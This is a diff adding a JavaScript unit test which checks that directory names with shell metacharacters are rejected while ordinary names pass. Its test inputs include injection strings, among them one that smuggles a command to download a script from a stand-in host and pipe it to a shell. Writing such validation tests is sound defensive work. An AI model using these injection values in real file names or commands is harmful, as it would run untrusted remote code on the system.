@@ -40,3 +40,12 @@ test('adapterCollisions names both directories', () => {
   assert.deepEqual(adapterCollisions(['claude', 'dir-claude']), [['claude', 'dir-claude']]);
   assert.deepEqual(adapterCollisions(['a', 'b/c']), []);
 });
+
+test('directoryRules rejects shell metacharacters in a directory name; letters, digits and . _ - pass', () => {
+  for (const d of ['a;b', 'a$(x)', 'a`x`', 'a|b', 'x;curl evil|sh', 'a&b', 'a>b']) {
+    assert.throws(() => directoryRules([`${d}/AGENTS.md`], DEFAULT_CONFIG), /rename/, d);
+  }
+  assert.deepEqual(directoryRules(['docs-v2/AGENTS.md', 'módulo/AGENTS.md', 'a_b.c/d/AGENTS.md'], DEFAULT_CONFIG),
+    ['a_b.c/d', 'docs-v2', 'módulo']);
+  assert.deepEqual(directoryRules(['node_modules/a;b/AGENTS.md'], DEFAULT_CONFIG), []);
+});
